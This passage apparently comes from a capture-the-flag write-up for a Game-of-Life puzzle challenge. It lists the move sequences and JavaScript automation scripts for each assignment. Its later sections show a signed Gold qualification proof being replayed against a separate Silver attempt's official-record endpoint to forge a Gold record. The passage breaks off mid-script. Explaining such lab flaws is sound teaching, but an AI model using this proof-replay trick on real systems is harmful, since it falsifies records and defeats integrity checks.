+<span class="katex-display"><span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML" display="block"><semantics><mrow><msub><mi>S</mi><mrow><mi>t</mi><mo>+</mo><mn>1</mn></mrow></msub><mo>=</mo><msub><mi>S</mi><mi>t</mi></msub></mrow><annotation encoding="application/x-tex">
+S_{t+1}=S_t
+</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="katex-base"><span class="katex-strut" style="height:0.8917em;vertical-align:-0.2083em;"></span><span class="mord"><span class="mord mathnormal" style="margin-right:0.0576em;">S</span><span class="msupsub"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.3011em;"><span style="top:-2.55em;margin-left:-0.0576em;margin-right:0.05em;"><span class="pstrut" style="height:2.7em;"></span><span class="katex-sizing reset-size6 size3 mtight"><span class="mord mtight"><span class="mord mathnormal mtight">t</span><span class="mbin mtight">+</span><span class="mord mtight">1</span></span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.2083em;"><span></span></span></span></span></span></span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="katex-base"><span class="katex-strut" style="height:0.8333em;vertical-align:-0.15em;"></span><span class="mord"><span class="mord mathnormal" style="margin-right:0.0576em;">S</span><span class="msupsub"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.2806em;"><span style="top:-2.55em;margin-left:-0.0576em;margin-right:0.05em;"><span class="pstrut" style="height:2.7em;"></span><span class="katex-sizing reset-size6 size3 mtight"><span class="mord mathnormal mtight">t</span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.15em;"><span></span></span></span></span></span></span></span></span></span></span>
+<p>In other words, advancing the simulation produces no changes.</p>
+<p>By simulating candidate interventions locally, it was possible to identify sequences that satisfied each assignment&rsquo;s objectives without spending attempts on the server.</p>
+<p>This produced three useful sequences: one for training, one for Gold, and one for Silver.</p>
+
+<h3 class="relative group">Relight the Toyshop
+    <div id="relight-the-toyshop" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#relight-the-toyshop" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The training assignment requires four Toyshop lights to be lit and the field to become stable within seven Frost Pulses.</p>
+<p>The allowed budget is five Winter Magic Changes.</p>
+<p>I found a solution using three changes and five pulses:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Frost Pulse</th>
+					<th>Cell</th>
+					<th>Action</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>1</td>
+					<td><code>(5,8)</code></td>
+					<td>Make alive</td>
+			</tr>
+			<tr>
+					<td>2</td>
+					<td><code>(7,8)</code></td>
+					<td>Make dead</td>
+			</tr>
+			<tr>
+					<td>3</td>
+					<td><code>(4,4)</code></td>
+					<td>Make alive</td>
+			</tr>
+			<tr>
+					<td>4</td>
+					<td>—</td>
+					<td>No change</td>
+			</tr>
+			<tr>
+					<td>5</td>
+					<td>—</td>
+					<td>No change</td>
+			</tr>
+	</tbody>
+</table>
+<p>The resulting field contained two stable Game of Life structures: a six-cell beehive and a four-cell block.</p>
+<p>The Toyshop had four illuminated cells in the required region, and the entire field was settled.</p>
+<p>I created the first automation script:</p>
+<p><strong><code>01-relight-toyshop.js</code></strong></p>
+<p>Its move sequence is represented directly in JavaScript:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">moves</span> <span style="color:#f92672">=</span> [
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">5</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">8</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">true</span> },
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">7</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">8</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">false</span> },
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">4</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">4</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">true</span> },
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">null</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">null</span>
+</span></span><span style="display:flex;"><span>];</span></span></code></pre></div></div>
+<p>The script retrieves the current attempt through <code>/api/overview</code>, verifies the starting generation and board fingerprint, then submits each pulse.</p>
+<p>After the fifth pulse, it checks the server&rsquo;s objective flags:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">goal</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">state</span>.<span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">goal</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">stable</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">habitat_ok</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">qualified</span>
+</span></span><span style="display:flex;"><span>) {
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">throw</span> <span style="color:#66d9ef">new</span> Error(<span style="color:#e6db74">&#34;Training objective not met.&#34;</span>);
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>When the server confirms that the objectives are satisfied, the script records the training result:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">await</span> <span style="color:#a6e22e">api</span>(<span style="color:#e6db74">`</span><span style="color:#e6db74">${</span><span style="color:#a6e22e">base</span><span style="color:#e6db74">}</span><span style="color:#e6db74">/record-training`</span>, {
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">revision</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">state</span>.<span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">revision</span>
+</span></span><span style="display:flex;"><span>});</span></span></code></pre></div></div>
+<p>This is important because the training assignment uses a different recording endpoint from the graded assignment.</p>
+<p>The server confirmed that the training was recorded, unlocking <strong>Clear the Toyshop Entrance</strong>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The script in action"
+    src="/images/santas-game-of-ice-2.png"
+    ></figure>
+</p>
+
+<h3 class="relative group">Clear the Toyshop Entrance – Gold
+    <div id="clear-the-toyshop-entrance--gold" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#clear-the-toyshop-entrance--gold" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The second assignment was more interesting.</p>
+<p>The player must clear four protected cells at the Toyshop entrance and leave the entire ice field stable before the sixteenth Frost Pulse.</p>
+<p>To earn Gold, the player must use no more than three Winter Magic Changes.</p>
+<p>The protected cells were located at:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span>[
+</span></span><span style="display:flex;"><span>    [<span style="color:#ae81ff">14</span>, <span style="color:#ae81ff">4</span>],
+</span></span><span style="display:flex;"><span>    [<span style="color:#ae81ff">13</span>, <span style="color:#ae81ff">5</span>],
+</span></span><span style="display:flex;"><span>    [<span style="color:#ae81ff">15</span>, <span style="color:#ae81ff">5</span>],
+</span></span><span style="display:flex;"><span>    [<span style="color:#ae81ff">14</span>, <span style="color:#ae81ff">6</span>]
+</span></span><span style="display:flex;"><span>]</span></span></code></pre></div></div>
+<p>These initially formed a stable pattern.</p>
+<p>Simply advancing the simulation would not remove them. The pattern had to be disturbed indirectly through changes made within the permitted Winter Magic region.</p>
+<p>The locally calculated solution required just two changes:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Frost Pulse</th>
+					<th>Cell</th>
+					<th>Action</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>1</td>
+					<td><code>(6,5)</code></td>
+					<td>Make alive</td>
+			</tr>
+			<tr>
+					<td>2</td>
+					<td><code>(7,7)</code></td>
+					<td>Make dead</td>
+			</tr>
+			<tr>
+					<td>3–13</td>
+					<td>—</td>
+					<td>No change</td>
+			</tr>
+	</tbody>
+</table>
+<p>After thirteen pulses, the protected cells were empty and the remaining population had settled into a stable four-cell block.</p>
+<p>This met both requirements: a clear entrance and a stable field.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Gold performance in Santa&rsquo;s Game of Ice"
+    src="/images/santas-game-of-ice-2.png"
+    ></figure>
+</p>
+<p>I implemented the solution in the second script:</p>
+<p><strong><code>02-clear-entrance-gold.js</code></strong></p>
+<p>The move sequence was:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">moves</span> <span style="color:#f92672">=</span> [
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">6</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">5</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">true</span> },
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">7</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">7</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">false</span> },
+</span></span><span style="display:flex;"><span>    ...Array(<span style="color:#ae81ff">11</span>).<span style="color:#a6e22e">fill</span>(<span style="color:#66d9ef">null</span>)
+</span></span><span style="display:flex;"><span>];</span></span></code></pre></div></div>
+<p>After completing the thirteen pulses, the script verified the result:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">attempt</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">state</span>.<span style="color:#a6e22e">attempt</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">entrance_clear</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">stable</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">qualified</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">edits_used</span> <span style="color:#f92672">!==</span> <span style="color:#ae81ff">2</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">earnable_grade</span> <span style="color:#f92672">!==</span> <span style="color:#e6db74">&#34;Gold&#34;</span>
+</span></span><span style="display:flex;"><span>) {
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">throw</span> <span style="color:#66d9ef">new</span> Error(<span style="color:#e6db74">&#34;Gold objective not met.&#34;</span>);
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>The server accepted the solution and classified the performance as Gold.</p>
+<p>The next step was to register the result in Official Records.</p>
+
+<h4 class="relative group">Understanding qualification proofs
+    <div id="understanding-qualification-proofs" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#understanding-qualification-proofs" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The normal recording procedure consists of two requests.</p>
+<p>First, the client asks the server to qualify the completed attempt:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">qualified</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">api</span>(
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">`</span><span style="color:#e6db74">${</span><span style="color:#a6e22e">base</span><span style="color:#e6db74">}</span><span style="color:#e6db74">/qualify`</span>,
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">revision</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">revision</span> }
+</span></span><span style="display:flex;"><span>);</span></span></code></pre></div></div>
+<p>The server returns a <code>proof</code> value.</p>
+<p>This proof is a signed, compressed token containing claims about the qualification result.</p>
+<p>The decoded claims include information such as:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;assignment&#34;</span>: <span style="color:#e6db74">&#34;clear-the-toyshop-entrance&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;fixture_version&#34;</span>: <span style="color:#e6db74">&#34;toyshop-entrance-field-v1&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;ruleset&#34;</span>: <span style="color:#e6db74">&#34;finite-b3-s23-v1&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;objective_outcome&#34;</span>: {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;assignment_objective_met&#34;</span>: <span style="color:#66d9ef">true</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;field_settled&#34;</span>: <span style="color:#66d9ef">true</span>
+</span></span><span style="display:flex;"><span>    },
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;grade&#34;</span>: <span style="color:#e6db74">&#34;Gold&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;purpose&#34;</span>: <span style="color:#e6db74">&#34;official-record-grade&#34;</span>
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>The full proof also includes additional metadata associated with its issuance.</p>
+<p>The token&rsquo;s signature is important: modifying the encoded claims directly would invalidate the signature.</p>
+<p>However, a valid signature does not automatically mean that the proof is being used in the correct context.</p>
+<p>The second request submits the proof to Official Records:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">await</span> <span style="color:#a6e22e">api</span>(<span style="color:#e6db74">`</span><span style="color:#e6db74">${</span><span style="color:#a6e22e">base</span><span style="color:#e6db74">}</span><span style="color:#e6db74">/official-record`</span>, {
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">revision</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">revision</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">proof</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">qualified</span>.<span style="color:#a6e22e">proof</span>
+</span></span><span style="display:flex;"><span>});</span></span></code></pre></div></div>
+<p>For the legitimate Gold performance, both requests referred to the same attempt.</p>
+<p>The server accepted the proof and created an Official Record with grade <code>Gold</code>.</p>
+<p>At this point, we had a valid Gold performance and a signed Gold qualification proof.</p>
+<p>That was exactly what we needed for the next phase.</p>
+
+<h3 class="relative group">Demonstrating the Silver-to-Gold vulnerability
+    <div id="demonstrating-the-silver-to-gold-vulnerability" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#demonstrating-the-silver-to-gold-vulnerability" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The NPC&rsquo;s statement was quite explicit:</p>
+<blockquote><p>I&rsquo;ve seen Silver performances show up as Gold in the Official Records.</p>
+</blockquote><p>A legitimate Gold performance was therefore not enough to solve the challenge.</p>
+<p>We needed to produce a separate performance that qualified for Silver, then demonstrate that Official Records could be made to contain Gold for that same attempt.</p>
+<p>The third script automates this entire process:</p>
+<p><strong><code>03-silver-to-gold.js</code></strong></p>
+
+<h4 class="relative group">Creating a legitimate Silver performance
+    <div id="creating-a-legitimate-silver-performance" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#creating-a-legitimate-silver-performance" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>I started a new attempt using the application&rsquo;s restart functionality.</p>
+<p>The initial board was identical to the one used for the Gold solution, but the new attempt had a different identifier.</p>
+<p>The Silver sequence added two more interventions:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Frost Pulse</th>
+					<th>Cell</th>
+					<th>Action</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>1</td>
+					<td><code>(6,5)</code></td>
+					<td>Make alive</td>
+			</tr>
+			<tr>
+					<td>2</td>
+					<td><code>(7,7)</code></td>
+					<td>Make dead</td>
+			</tr>
+			<tr>
+					<td>3</td>
+					<td><code>(3,4)</code></td>
+					<td>Make dead</td>
+			</tr>
+			<tr>
+					<td>4</td>
+					<td><code>(4,6)</code></td>
+					<td>Make alive</td>
+			</tr>
+			<tr>
+					<td>5–13</td>
+					<td>—</td>
+					<td>No change</td>
+			</tr>
+	</tbody>
+</table>
+<p>This produced a stable field with the Toyshop entrance cleared, but required four Winter Magic Changes.</p>
+<p>The server correctly classified the result as Silver.</p>
+<p>The move sequence was:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">moves</span> <span style="color:#f92672">=</span> [
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">6</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">5</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">true</span> },
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">7</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">7</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">false</span> },
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">3</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">4</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">false</span> },
+</span></span><span style="display:flex;"><span>    { <span style="color:#a6e22e">x</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">4</span>, <span style="color:#a6e22e">y</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">6</span>, <span style="color:#a6e22e">alive</span><span style="color:#f92672">:</span> <span style="color:#66d9ef">true</span> }
+</span></span><span style="display:flex;"><span>];</span></span></code></pre></div></div>
+<p>The script explicitly verifies the server&rsquo;s assessment before attempting any manipulation:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">a</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">silver</span>.<span style="color:#a6e22e">attempt</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">a</span>.<span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">entrance_clear</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">a</span>.<span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">stable</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">!</span><span style="color:#a6e22e">a</span>.<span style="color:#a6e22e">goal</span>.<span style="color:#a6e22e">qualified</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">a</span>.<span style="color:#a6e22e">edits_used</span> <span style="color:#f92672">!==</span> <span style="color:#ae81ff">4</span> <span style="color:#f92672">||</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">a</span>.<span style="color:#a6e22e">earnable_grade</span> <span style="color:#f92672">!==</span> <span style="color:#e6db74">&#34;Silver&#34;</span>
+</span></span><span style="display:flex;"><span>) {
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">throw</span> <span style="color:#66d9ef">new</span> Error(
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;Server did not confirm Silver.&#34;</span>
+</span></span><span style="display:flex;"><span>    );
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>This check matters because we needed evidence that the actual performance was Silver. Merely changing a label in the browser would not demonstrate the intended vulnerability.</p>
+
+<h4 class="relative group">Replaying the Gold proof
+    <div id="replaying-the-gold-proof" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#replaying-the-gold-proof" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Having retained the earlier Gold attempt, I requested a fresh Gold qualification proof from the server.</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#a6e22e">gold</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">getAttempt</span>(<span style="color:#a6e22e">gold</span>.<span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">id</span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">qualified</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">api</span>(
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">`</span><span style="color:#e6db74">${</span><span style="color:#a6e22e">url</span>(<span style="color:#a6e22e">gold</span>.<span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">id</span>)<span style="color:#e6db74">}</span><span style="color:#e6db74">/qualify`</span>,
+</span></span><span style="display:flex;"><span>    {
+</span></span><span style="display:flex;"><span>        <span style="color:#a6e22e">revision</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">gold</span>.<span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">revision</span>
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">goldProof</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">qualified</span>.<span style="color:#a6e22e">proof</span>;</span></span></code></pre></div></div>
+<p>Ordinarily, this proof should only be accepted in the context for which it was issued.</p>
+<p>Instead, I submitted it to the Official Records endpoint for the separate Silver attempt.</p>
+<p>The critical request was:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">submission</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">api</span>(
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">`</span><span style="color:#e6db74">${</span><span style="color:#a6e22e">url</span>(<span style="color:#a6e22e">silverId</span>)<span style="color:#e6db74">}</span><span style="color:#e6db74">/official-record`</span>,
+</span></span><span style="display:flex;"><span>    {
+</span></span><span style="display:flex;"><span>        <span style="color:#a6e22e">revision</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">silver</span>.<span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">revision</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#a6e22e">proof</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">goldProof</span>
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>);</span></span></code></pre></div></div>
+<p>Notice the mismatch:</p>
+<ul>
+<li>The <strong>URL</strong> identifies the Silver attempt.</li>
+<li>The <strong>revision</strong> belongs to the Silver attempt.</li>
+<li>The <strong>proof</strong> was issued for the Gold attempt.</li>
+</ul>
+<p>The signed proof itself was not modified.</p>
+<p>The server accepted the request.</p>
+<p>This was the vulnerability.</p>
+
+<h4 class="relative group">Verifying the integrity violation
+    <div id="verifying-the-integrity-violation" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#verifying-the-integrity-violation" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>A successful HTTP response alone would not have been sufficient evidence.</p>
+<p>I retrieved the Silver attempt&rsquo;s state again and examined its Official Records.</p>
+<p>The script searched for an official Gold record targeting the Silver attempt:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">verified</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">getAttempt</span>(<span style="color:#a6e22e">silverId</span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">matching</span> <span style="color:#f92672">=</span> (
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">verified</span>.<span style="color:#a6e22e">official_records</span> <span style="color:#f92672">||</span> []
+</span></span><span style="display:flex;"><span>).<span style="color:#a6e22e">find</span>(<span style="color:#a6e22e">record</span> =&gt;
